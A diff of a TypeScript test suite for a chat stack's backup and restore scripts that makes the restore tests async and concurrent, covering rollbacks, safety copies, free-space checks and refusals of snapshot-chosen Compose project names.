-  it("refuses before writing or stopping anything while an interrupted restore's safety copy is in /data", () => {
+  it("refuses before writing or stopping anything while an interrupted restore's safety copy is in /data", async () => {
     const fixture = stackFixture();
     const before = fs.readFileSync(fixture.envTarget, "utf8");
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, safetyCopy: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).toBe(1);
     expect(res.output).toMatch(/An interrupted restore left \.confab-restore-old in the data volume confab_data/);
     expect(res.output).toMatch(/--discard-safety-copy/);
@@ -1735,22 +1749,22 @@ process.exit(1);
     expect(fs.existsSync(path.join(fixture.backupDir, ".backup.lock"))).toBe(false);
   });
 
-  it("refuses before writing or stopping anything while an earlier restore's data helper still runs", () => {
+  it("refuses before writing or stopping anything while an earlier restore's data helper still runs", async () => {
     const fixture = stackFixture();
     const before = fs.readFileSync(fixture.envTarget, "utf8");
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, helperStillRunning: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).toBe(1);
     expect(res.output).toMatch(/A data helper container \(hlp1\) is still running against \/data: a restore's helper, or the online snapshot helper of a backup that was killed/);
     expect(docker.calls().some((args) => args.includes("stop") || args.includes("up") || (args[0] === "run" && args[args.length - 1]!.includes('echo "restore-state $(state)"')))).toBe(false);
     expect(fs.readFileSync(fixture.envTarget, "utf8")).toBe(before);
   });
 
-  it("treats a safety copy found by the swap itself as a refusal: it never rolls /data back to it", () => {
+  it("treats a safety copy found by the swap itself as a refusal: it never rolls /data back to it", async () => {
     const fixture = stackFixture();
     fs.rmSync(fixture.envTarget);
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, fresh: true, swapRefuses: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).toBe(1);
     expect(res.output).toMatch(/An interrupted restore left \.confab-restore-old in the data volume/);
     expect(res.output).toMatch(/Restore failed before replacing \/data/);
@@ -1758,7 +1772,8 @@ process.exit(1);
     expect(fs.existsSync(fixture.envTarget)).toBe(false);
   });
 
-  it("says at once that a Ctrl-C was noted while a long data swap runs", async () => {
+  // Times how soon the notice comes, so nothing may run beside it.
+  it("says at once that a Ctrl-C was noted while a long data swap runs", { concurrent: false }, async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, helperSleepMs: 4_000 });
     const child = spawn(process.execPath, [RESTORE_SCRIPT, "--snapshot", fixture.snapshotId], {
@@ -1814,7 +1829,7 @@ childProcess.spawnSync = (file, args, options) => {
   if (left === 0 || !args.some((arg) => arg.includes("restore-data-ok"))) return real(file, args, options);
   left -= 1;
   process.kill(0, ${JSON.stringify(signal)});
-  return real("/bin/sh", ["-c", ${JSON.stringify(`kill -${signal.slice(3)} $$`)}], options);
+  return real("/bin/sh", ["-c", ${JSON.stringify(endedBy(signal))}], options);
 };
 syncBuiltinESMExports();
 `;
@@ -1846,11 +1861,11 @@ syncBuiltinESMExports();
     expect(rollbacks(docker.calls())).toHaveLength(1);
   });
 
-  it("is refused before the restore stops or writes anything", () => {
+  it("is refused before the restore stops or writes anything", async () => {
     const fixture = stackFixture();
     fs.appendFileSync(fixture.envTarget, REFUSED_LINE);
     const docker = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: false });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/env file .*refuse, so a rollback could not restart the stack in place.*no live state was changed/s);
     expect(res.output).toMatch(/line 4/);
@@ -1858,10 +1873,10 @@ syncBuiltinESMExports();
     expect(fs.readFileSync(fixture.envTarget, "utf8")).toBe(`${LIVE_ENV}${REFUSED_LINE}`);
   });
 
-  it("cannot keep the previous stack down when the data swap fails", () => {
+  it("cannot keep the previous stack down when the data swap fails", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).not.toBe(0);
     // A failed swap may be half done, so it is rolled back like any failure after the swap began.
     expect(res.output).toMatch(/Restore failed after it began replacing \/data/);
@@ -1870,10 +1885,10 @@ syncBuiltinESMExports();
     expect(res.output).not.toMatch(/Rollback could not bring the previous stack back/);
   });
 
-  it("cannot keep the previous stack down when the restored stack fails to start", () => {
+  it("cannot keep the previous stack down when the restored stack fails to start", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/docker compose up failed after restoring data/);
     expect(docker.calls().filter((args) => args[0] === "compose" && args.includes("up"))).toHaveLength(2);
@@ -1881,10 +1896,10 @@ syncBuiltinESMExports();
     expect(fs.readFileSync(fixture.envTarget, "utf8")).toBe(`${LIVE_ENV}${REFUSED_LINE}`);
   });
 
-  it("leaves chat stopped, and says why and what to run, when the data roll-back does not finish", () => {
+  it("leaves chat stopped, and says why and what to run, when the data roll-back does not finish", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: true, rollbackFails: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).toBe(1);
     expect(res.output).toMatch(/CRITICAL: could not roll back \/data: [\s\S]*No space left on device/);
     expect(res.output).toMatch(/\/data is not complete: it holds an incomplete copy of the snapshot, and \.confab-restore-old holds all of the data from before that restore\. Chat was left stopped on purpose\./);
@@ -1897,7 +1912,7 @@ syncBuiltinESMExports();
   const savedConfigDirs = (fixture: { backupDir: string }) =>
     fs.readdirSync(fixture.backupDir).filter((entry) => entry.startsWith(".restore-previous-config-"));
 
-  it("names a previous configuration an earlier restore left at its start, and removes it after succeeding once it is a day old", () => {
+  it("names a previous configuration an earlier restore left at its start, and removes it after succeeding once it is a day old", async () => {
     const fixture = stackFixture();
     const leftover = (name: string, ageMs: number) => {
       const dir = path.join(fixture.backupDir, name);
@@ -1909,7 +1924,7 @@ syncBuiltinESMExports();
     const old = leftover(".restore-previous-config-2026-01-01T00-00-00-000Z-1", 2 * 24 * 3_600_000);
     const recent = leftover(".restore-previous-config-2026-01-02T00-00-00-000Z-2", 60_000);
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, upSucceeds: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status, res.output).toBe(0);
     for (const dir of [old, recent]) {
       expect(res.output).toContain(`${dir} was left by a restore that crashed or could not roll back`);
@@ -1918,22 +1933,22 @@ syncBuiltinESMExports();
     expect(savedConfigDirs(fixture)).toEqual([path.basename(recent)]);
   });
 
-  it("saves the previous configuration before changing it, and removes it once the roll-back put it back", () => {
+  it("saves the previous configuration before changing it, and removes it once the roll-back put it back", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: false });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/the previous stack is running again/);
     expect(fs.readFileSync(fixture.envTarget, "utf8")).toBe(LIVE_ENV);
     expect(savedConfigDirs(fixture)).toEqual([]);
   });
 
-  it.skipIf(process.getuid?.() === 0)("names the directory that holds the previous configuration when it could not be put back", () => {
+  it.skipIf(process.getuid?.() === 0)("names the directory that holds the previous configuration when it could not be put back", async () => {
     const fixture = stackFixture();
     const configDir = path.dirname(fixture.envTarget);
     const docker = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: false, lockOnSwap: configDir });
     try {
-      const res = runRestore(fixture, { PATH: docker.PATH });
+      const res = await runRestore(fixture, { PATH: docker.PATH });
       expect(res.status).not.toBe(0);
       const [saved] = savedConfigDirs(fixture);
       expect(saved).toBeDefined();
@@ -1952,12 +1967,12 @@ syncBuiltinESMExports();
     }
   });
 
-  it.skipIf(process.getuid?.() === 0)("names that directory in the message that tells the operator to put the configuration back", () => {
+  it.skipIf(process.getuid?.() === 0)("names that directory in the message that tells the operator to put the configuration back", async () => {
     const fixture = stackFixture();
     const configDir = path.dirname(fixture.envTarget);
     const docker = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: false, rollbackFails: true, lockOnSwap: configDir });
     try {
-      const res = runRestore(fixture, { PATH: docker.PATH });
+      const res = await runRestore(fixture, { PATH: docker.PATH });
       expect(res.status).toBe(1);
       const [saved] = savedConfigDirs(fixture);
       expect(saved).toBeDefined();
@@ -1967,16 +1982,16 @@ syncBuiltinESMExports();
     }
   });
 
-  it("--roll-back-to-safety-copy says the data is back when only the start fails, and a second run starts workerd", () => {
+  it("--roll-back-to-safety-copy says the data is back when only the start fails, and a second run starts workerd", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "swapped", startFails: 2 });
-    const first = runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
+    const first = await runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
     expect(first.status).toBe(1);
     expect(first.output).toMatch(/Put the data from before the interrupted restore back[^\n]* Only starting workerd again failed: [\s\S]*injected start failure/);
     expect(first.output).toMatch(/\/data holds the data from before the interrupted restore, complete\. Fix what the message names, then run --roll-back-to-safety-copy again: it starts workerd\./);
     expect(docker.containerRunning()).toBe(false);
     expect(docker.calls().some((args) => args[0] === "run" && args[args.length - 1]!.includes("finish-data-ok"))).toBe(false);
-    const second = runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
+    const second = await runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
     expect(second.status).toBe(0);
     expect(second.output).toMatch(/already holds the data from before the interrupted restore, complete; started workerd/);
     expect(second.output).not.toMatch(/nothing to do/);
@@ -1984,37 +1999,37 @@ syncBuiltinESMExports();
     expect(docker.calls().some((args) => args[0] === "run" && args[args.length - 1]!.includes("finish-data-ok"))).toBe(true);
   });
 
-  it("is refused before anything is stopped or written when the snapshot does not fit beside the data", () => {
+  it("is refused before anything is stopped or written when the snapshot does not fit beside the data", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, freeBlocks: 16_000 });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).toBe(1);
     expect(res.output).toMatch(/Not enough free space for the restore: the file system that holds \/data has 62\.5 MiB \(65536000 bytes\) free, and the snapshot needs 64\.\d MiB \(\d+ bytes: its \d+ bytes in \d+ files, two 4096-byte blocks a file, and 64\.0 MiB to spare\)[\s\S]*no live state was changed\. If you are sure it fits, run the restore with --skip-free-space-check/);
     expect(docker.calls().some((args) => args.includes("stop") || args.includes("up") || (args[0] === "run" && args[args.length - 1]!.includes("restore-data-ok")))).toBe(false);
     expect(docker.containerRunning()).toBe(true);
   });
 
-  it("goes past the free-space check with --skip-free-space-check, and says the check was not enforced", () => {
+  it("goes past the free-space check with --skip-free-space-check, and says the check was not enforced", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: false, freeBlocks: 16_000 });
-    const res = runRestore(fixture, { PATH: docker.PATH }, ["--snapshot", fixture.snapshotId, "--skip-free-space-check"]);
+    const res = await runRestore(fixture, { PATH: docker.PATH }, ["--snapshot", fixture.snapshotId, "--skip-free-space-check"]);
     expect(res.output).not.toMatch(/Not enough free space/);
     expect(res.output).toMatch(/warning: Free space for the restore: 62\.5 MiB [^\n]*\(--skip-free-space-check: not enforced\)/);
     expect(docker.calls().some((args) => args[0] === "run" && args[args.length - 1]!.includes("restore-data-ok"))).toBe(true);
   });
 
-  it("after its roll-back could not put the data back, --roll-back-to-safety-copy brings the stack up as that roll-back would have", () => {
+  it("after its roll-back could not put the data back, --roll-back-to-safety-copy brings the stack up as that roll-back would have", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, rollbackFails: true, restoreState: "idle" });
     const record = path.join(fixture.backupDir, ".restore-left-chat-stopped");
-    const restore = runRestore(fixture, { PATH: docker.PATH });
+    const restore = await runRestore(fixture, { PATH: docker.PATH });
     expect(restore.status).toBe(1);
     expect(restore.output).toMatch(/\/data is not the data from before the restore: [^\n]* Chat was left stopped on purpose\. [^\n]*--roll-back-to-safety-copy \(it continues where this roll-back stopped, then brings the stack up again with the configuration in place/);
     expect(JSON.parse(fs.readFileSync(record, "utf8"))).toEqual({ services: ["caddy", "workerd"] });
     expect(docker.containerRunning()).toBe(false);
     const ups = () => docker.calls().filter((args) => args[0] === "compose" && args.includes("up"));
     expect(ups()).toHaveLength(1);
-    const rolled = runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
+    const rolled = await runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
     expect(rolled.status).toBe(0);
     expect(rolled.output).toMatch(/Put the data from before the interrupted restore back[^\n]* The restore had left the stack stopped; it is up again with the configuration in place \(caddy, workerd\)\./);
     expect(ups()).toHaveLength(2);
@@ -2024,41 +2039,41 @@ syncBuiltinESMExports();
     expect(docker.calls().some((args) => args[0] === "run" && args[args.length - 1]!.includes("finish-data-ok"))).toBe(true);
   });
 
-  it("a restore clears an older record that chat was left stopped, so a later roll-back leaves a stopped workerd stopped", () => {
+  it("a restore clears an older record that chat was left stopped, so a later roll-back leaves a stopped workerd stopped", async () => {
     const fixture = stackFixture();
     const record = path.join(fixture.backupDir, ".restore-left-chat-stopped");
     // An earlier restore left this record and --discard-safety-copy kept the data it had stopped for.
     fs.writeFileSync(record, `${JSON.stringify({ services: ["caddy", "workerd"] })}\n`, { mode: 0o600 });
     const failing = installStackDocker(fixture, { helperFails: true, editEnvOnInspect: false });
-    const restore = runRestore(fixture, { PATH: failing.PATH });
+    const restore = await runRestore(fixture, { PATH: failing.PATH });
     expect(restore.status).not.toBe(0);
     expect(restore.output).toMatch(/the previous stack is running again/);
     expect(fs.existsSync(record)).toBe(false);
     // Another restore was then interrupted; the operator rolls it back with workerd stopped on purpose.
     const stopped = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "swapped", running: false });
     const callsBefore = stopped.calls().length;
-    const rolled = runRestore(fixture, { PATH: stopped.PATH }, ["--roll-back-to-safety-copy"]);
+    const rolled = await runRestore(fixture, { PATH: stopped.PATH }, ["--roll-back-to-safety-copy"]);
     expect(rolled.status).toBe(0);
     expect(rolled.output).toMatch(/workerd was not running and was left stopped\./);
     expect(stopped.calls().slice(callsBefore).some((args) => args.includes("up") || args.includes("start"))).toBe(false);
     expect(stopped.containerRunning()).toBe(false);
   });
 
-  it("--discard-safety-copy deletes an older record that chat was left stopped", () => {
+  it("--discard-safety-copy deletes an older record that chat was left stopped", async () => {
     const fixture = stackFixture();
     const record = path.join(fixture.backupDir, ".restore-left-chat-stopped");
     fs.writeFileSync(record, `${JSON.stringify({ services: ["caddy", "workerd"] })}\n`, { mode: 0o600 });
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "swapped", running: true });
-    const discarded = runRestore(fixture, { PATH: docker.PATH }, ["--discard-safety-copy"]);
+    const discarded = await runRestore(fixture, { PATH: docker.PATH }, ["--discard-safety-copy"]);
     expect(discarded.status).toBe(0);
     expect(discarded.output).toMatch(/Deleted \.confab-restore-old/);
     expect(fs.existsSync(record)).toBe(false);
   });
 
-  it("--roll-back-to-safety-copy leaves a stopped workerd stopped when no restore recorded that it stopped chat", () => {
+  it("--roll-back-to-safety-copy leaves a stopped workerd stopped when no restore recorded that it stopped chat", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "swapped", running: false });
-    const rolled = runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
+    const rolled = await runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
     expect(rolled.status).toBe(0);
     expect(rolled.output).toMatch(/workerd was not running and was left stopped\./);
     expect(docker.calls().some((args) => args.includes("up") || args.includes("start"))).toBe(false);
@@ -2070,10 +2085,10 @@ syncBuiltinESMExports();
     ["partial", true, "2026-01-01T00:00:00Z", /But workerd is running, so chat may have written to that incomplete data, and the roll-back would delete what it wrote\. Nothing was changed\./],
     ["split", false, "2027-01-15T08:00:05.123456789Z", /But workerd was started at 2027-01-15T08:00:05\.123Z, after the restore stopped \(its phase marker was written at 2027-01-15T08:00:00\.000Z\), so chat may have written/],
     ["undoing", false, "2027-01-15T08:00:01Z", /But workerd was started at 2027-01-15T08:00:01\.000Z, after the restore stopped/],
-  ])("--roll-back-to-safety-copy refuses %s when chat ran on it since the restore stopped (running: %s, started %s), changing nothing", (restoreState, running, startedAt, said) => {
+  ])("--roll-back-to-safety-copy refuses %s when chat ran on it since the restore stopped (running: %s, started %s), changing nothing", async (restoreState, running, startedAt, said) => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState, running, startedAt, phaseMtime: MARKER, phase: restoreState === "split" ? "aside" : restoreState });
-    const rolled = runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
+    const rolled = await runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
     expect(rolled.status).toBe(1);
     expect(rolled.output).toMatch(said);
     expect(rolled.output).toMatch(/Follow "Chat was started on an incomplete volume" in docs\/deployment\.md: .*then run --roll-back-to-safety-copy --discard-writes-to-incomplete-data\./);
@@ -2081,31 +2096,31 @@ syncBuiltinESMExports();
     expect(docker.containerRunning()).toBe(running);
   });
 
-  it("--roll-back-to-safety-copy --discard-writes-to-incomplete-data rolls back a stopped workerd's incomplete volume, but never one it runs on", () => {
+  it("--roll-back-to-safety-copy --discard-writes-to-incomplete-data rolls back a stopped workerd's incomplete volume, but never one it runs on", async () => {
     const fixture = stackFixture();
     const running = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "partial", running: true, startedAt: "2027-01-15T08:00:05Z", phaseMtime: MARKER });
-    const refused = runRestore(fixture, { PATH: running.PATH }, ["--roll-back-to-safety-copy", "--discard-writes-to-incomplete-data"]);
+    const refused = await runRestore(fixture, { PATH: running.PATH }, ["--roll-back-to-safety-copy", "--discard-writes-to-incomplete-data"]);
     expect(refused.status).toBe(1);
     expect(refused.output).toMatch(/But workerd is running/);
     expect(running.calls().some((args) => args[0] === "run" && args[args.length - 1]!.includes("rollback-data-ok"))).toBe(false);
     const stopped = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "partial", running: false, startedAt: "2027-01-15T08:00:05Z", phaseMtime: MARKER });
-    const rolled = runRestore(fixture, { PATH: stopped.PATH }, ["--roll-back-to-safety-copy", "--discard-writes-to-incomplete-data"]);
+    const rolled = await runRestore(fixture, { PATH: stopped.PATH }, ["--roll-back-to-safety-copy", "--discard-writes-to-incomplete-data"]);
     expect(rolled.status).toBe(0);
     expect(rolled.output).toMatch(/deleted the incomplete copy of the snapshot[^\n]* workerd was not running and was left stopped\./);
   });
 
-  it("--roll-back-to-safety-copy goes on when workerd last started before the restore wrote its marker", () => {
+  it("--roll-back-to-safety-copy goes on when workerd last started before the restore wrote its marker", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "split", running: false, startedAt: "2027-01-15T08:00:00.900Z", phaseMtime: MARKER });
-    const rolled = runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
+    const rolled = await runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
     expect(rolled.status).toBe(0);
     expect(rolled.output).toMatch(/Moved the rest of the data[^\n]* workerd was not running and was left stopped\./);
   });
 
-  it("--roll-back-to-safety-copy never says the data from before is back when a finished restore's clean-up was cut short", () => {
+  it("--roll-back-to-safety-copy never says the data from before is back when a finished restore's clean-up was cut short", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, restoreState: "leftover", phase: "swapped", running: false });
-    const rolled = runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
+    const rolled = await runRestore(fixture, { PATH: docker.PATH }, ["--roll-back-to-safety-copy"]);
     expect(rolled.status).toBe(0);
     expect(rolled.output).not.toMatch(/already holds the data from before/);
     expect(rolled.output).toMatch(/The interrupted restore had been verified and committed before it stopped, so there is nothing to roll back: \/data holds the restored data\. Deleted \.confab-restore-done, the data from before that restore/);
@@ -2113,21 +2128,21 @@ syncBuiltinESMExports();
     expect(docker.containerRunning()).toBe(false);
   });
 
-  it("says the previous stack is back only when every service that ran before runs again", () => {
+  it("says the previous stack is back only when every service that ran before runs again", async () => {
     const fixture = stackFixture();
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: true, caddyStaysDown: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).toBe(1);
     expect(res.output).toMatch(/Rollback could not bring the previous stack back: caddy container cdy1 is not running/);
     expect(res.output).not.toMatch(/running again/);
   });
 
-  it("on a host with no workerd but a Caddy, removes only what the restore created and starts that Caddy again", () => {
+  it("on a host with no workerd but a Caddy, removes only what the restore created and starts that Caddy again", async () => {
     const fixture = buildSnapshotFixture();
     fs.writeFileSync(fixture.composeTarget, REAL_COMPOSE_YAML);
     fs.writeFileSync(fixture.envTarget, LIVE_ENV, { mode: 0o640 });
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, fresh: true, caddyBefore: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/No previous workerd container existed/);
     expect(res.output).toMatch(/removed the 1 container, 1 network the restore created; caddy, which ran before, is running again/);
@@ -2136,11 +2151,11 @@ syncBuiltinESMExports();
     expect(docker.containerExists()).toBe(false);
   });
 
-  it("on a new host, removes the restored containers, then deletes the env file it created", () => {
+  it("on a new host, removes the restored containers, then deletes the env file it created", async () => {
     const fixture = buildSnapshotFixture();
     fs.writeFileSync(fixture.composeTarget, REAL_COMPOSE_YAML);
     const docker = installStackDocker(fixture, { helperFails: false, editEnvOnInspect: false, fresh: true });
-    const res = runRestore(fixture, { PATH: docker.PATH });
+    const res = await runRestore(fixture, { PATH: docker.PATH });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/Restore failed after it began replacing \/data/);
     expect(res.output).toMatch(/No previous workerd container existed/);
@@ -2150,8 +2165,8 @@ syncBuiltinESMExports();
   });
 });
 
-describe("a backup of a deployment the restore would refuse", () => {
-  it("warns when the snapshot is taken, naming what the restore would refuse", () => {
+describe.concurrent("a backup of a deployment the restore would refuse", () => {
+  it("warns when the snapshot is taken, naming what the restore would refuse", async () => {
     const fixture = buildSnapshotFixture({
       // Caddy mounting workerd's data volume: the restore refuses this render.
       mutateRenderedCompose: (rendered) => (rendered.services.caddy.volumes[1].source = "data"),
@@ -2159,18 +2174,13 @@ describe("a backup of a deployment the restore would refuse", () => {
     fs.writeFileSync(fixture.composeTarget, REAL_COMPOSE_YAML);
     fs.writeFileSync(path.join(fixture.fakeRepoRoot, "wrangler.jsonc"), REAL_WRANGLER_JSONC);
     fs.writeFileSync(fixture.envTarget, "APP_URL=https://chat.example.test\n");
-    const result = spawnSync(process.execPath, [path.join(REPO_ROOT, "scripts", "backup.mjs")], {
-      cwd: REPO_ROOT,
-      env: {
-        ...process.env,
-        PATH: installFakeDocker(fixture),
-        CONFAB_REPO_ROOT: fixture.fakeRepoRoot,
-        CONFAB_BACKUP_DIR: path.join(fixture.root, "new-backups"),
-        CONFAB_COMPOSE_FILE: fixture.composeTarget,
-        CONFAB_ENV_FILE: fixture.envTarget,
-      },
-      encoding: "utf8",
-      timeout: 30_000,
+    const result = await runNode([path.join(REPO_ROOT, "scripts", "backup.mjs")], {
+      ...process.env,
+      PATH: installFakeDocker(fixture),
+      CONFAB_REPO_ROOT: fixture.fakeRepoRoot,
+      CONFAB_BACKUP_DIR: path.join(fixture.root, "new-backups"),
+      CONFAB_COMPOSE_FILE: fixture.composeTarget,
+      CONFAB_ENV_FILE: fixture.envTarget,
     });
     const output = `${result.stdout}\n${result.stderr}`;
     // The fake docker has no containers, so the backup stops after the warning.
@@ -2205,14 +2215,14 @@ describe("the Compose project name", () => {
     }
   });
 
-  it("is never the snapshot's choice: with no compose.yaml in place and no CONFAB_PROJECT, the restore stops", () => {
+  it("is never the snapshot's choice: with no compose.yaml in place and no CONFAB_PROJECT, the restore stops", async () => {
     const fixture = buildSnapshotFixture({
       projectName: "nextcloud",
       composeYaml: REAL_COMPOSE_YAML.replace("name: confab\n", "name: nextcloud\n"),
       mutateRenderedCompose: (rendered) => (rendered.name = "nextcloud"),
     });
     const callsFile = path.join(fixture.root, "compose-calls.jsonl");
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, { recordComposeArgsFile: callsFile }),
       CONFAB_PROJECT: undefined,
     });
@@ -2223,7 +2233,7 @@ describe("the Compose project name", () => {
     expect(fs.existsSync(callsFile)).toBe(false);
   });
 
-  it("comes from the compose.yaml already in place, not from the snapshot", () => {
+  it("comes from the compose.yaml already in place, not from the snapshot", async () => {
     const fixture = buildSnapshotFixture({
       projectName: "evil",
       composeYaml: REAL_COMPOSE_YAML.replace("name: confab\n", "name: evil\n"),
@@ -2231,7 +2241,7 @@ describe("the Compose project name", () => {
     });
     fs.writeFileSync(fixture.composeTarget, REAL_COMPOSE_YAML);
     const callsFile = path.join(fixture.root, "compose-calls.jsonl");
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { recordComposeArgsFile: callsFile }) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture, { recordComposeArgsFile: callsFile }) });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/project "evil".*project "confab"/);
     expect(res.output).toMatch(/no live state was changed/i);
@@ -2239,9 +2249,9 @@ describe("the Compose project name", () => {
     expect(fs.existsSync(callsFile)).toBe(false);
   });
 
-  it("names both projects, and offers no command that would act on the name the snapshot chose", () => {
+  it("names both projects, and offers no command that would act on the name the snapshot chose", async () => {
     const fixture = buildSnapshotFixture();
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture), CONFAB_PROJECT: "chat" });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture), CONFAB_PROJECT: "chat" });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/compose\.yaml names Compose project "confab"[^\n]*project "chat" \(from CONFAB_PROJECT\)/);
     // The snapshot chose "confab": a ready-made command would take "chat" down
@@ -2253,27 +2263,27 @@ describe("the Compose project name", () => {
     expect(fs.existsSync(fixture.composeTarget)).toBe(false);
   });
 
-  it("points a 0.2.0-beta.1 snapshot (project team-chat) at the upgrade steps", () => {
+  it("points a 0.2.0-beta.1 snapshot (project team-chat) at the upgrade steps", async () => {
     const fixture = buildSnapshotFixture({ composeYaml: REAL_COMPOSE_YAML.replace("name: confab\n", "name: team-chat\n") });
     fs.writeFileSync(fixture.composeTarget, REAL_COMPOSE_YAML);
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture) });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/project "team-chat"[^\n]*project "confab" \(from the name: in /);
     expect(res.output).toMatch(/"Upgrading from a Team Chat install \(0\.2\.0-beta\.1\)"/);
     expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe(REAL_COMPOSE_YAML);
   });
 
-  it("must match the snapshot's compose.yaml when the snapshot's manifest names it", () => {
+  it("must match the snapshot's compose.yaml when the snapshot's manifest names it", async () => {
     const fixture = buildSnapshotFixture({ composeYaml: REAL_COMPOSE_YAML.replace("name: confab\n", "name: evil\n") });
     fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
-    const res = runRestore(fixture, { PATH: installFakeDocker(fixture) });
+    const res = await runRestore(fixture, { PATH: installFakeDocker(fixture) });
     expect(res.status).not.toBe(0);
     expect(res.output).toMatch(/project "evil".*project "confab"/);
     expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
   });
 });
 
-describe("a Compose project that another stack on this host uses", () => {
+describe.concurrent("a Compose project that another stack on this host uses", () => {
   // The operator followed the refusal's advice and set CONFAB_PROJECT to the
   // name the snapshot chose, which is another app's stack.
   function otherStackFixture() {
@@ -2286,10 +2296,10 @@ describe("a Compose project that another stack on this host uses", () => {
     return fixture;
   }
 
-  it("is refused before anything is written or Compose is run, when its containers came from another directory", () => {
+  it("is refused before anything is written or Compose is run, when its containers came from another directory", async () => {
     const fixture = otherStackFixture();
     const callsFile = path.join(fixture.root, "compose-calls.jsonl");
-    const res = runRestore(fixture, {
+    const res = await runRestore(fixture, {
       PATH: installFakeDocker(fixture, {
         recordComposeArgsFile: callsFile,
         projectContainers: [["nextcloud-app-1", "/srv/nextcloud"]],
